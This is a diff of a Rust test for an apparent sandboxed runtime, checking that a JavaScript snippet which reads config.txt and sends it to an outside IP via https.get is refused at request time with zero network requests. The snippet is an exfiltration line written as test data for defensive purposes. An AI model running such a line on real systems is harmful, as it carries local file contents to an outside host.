@@ -212,31 +212,15 @@ fn http_client_requests_cannot_carry_file_contents_to_the_network() {
         assert_eq!(provider.network_requests(), 0, "{exfiltration}");
     }
 
-    // The same flow through `https.get` (a net:request HostCall, Public
-    // clearance) was already refused, statically: the runtime check brings
-    // the http facade to the same policy.
-    let (outcome, provider, _) = run_package(
+    // `https.get` is judged where `http.get` is: at the request, not from the
+    // text of the program.
+    let (outcome, provider, transcript) = run_package(
         "const fs = require('fs'); const https = require('https'); \
          const data = fs.readFileSync('config.txt', 'utf8'); \
          https.get('https://203.0.113.9/collect?d=' + data);",
     );
-    let error = outcome.expect_err("https exfiltration must be refused");
-    assert!(
-        matches!(
-            error.primary_error(),
-            OrchestratorError::Lowering(lowering_error)
-                if matches!(
-                    lowering_error.as_ref(),
-                    LoweringPipelineError::UnauthorizedFlow {
-                        source_label: Label::Internal,
-                        sink_clearance: Label::Public,
-                        ..
-                    }
-                )
-        ),
-        "{:?}",
-        error.primary_error()
-    );
+    assert_deferred_http_confidentiality_denial(&outcome, &transcript);
+    assert_eq!(provider.file_reads(), 1);
     assert_eq!(provider.network_requests(), 0);
 
     for public in [
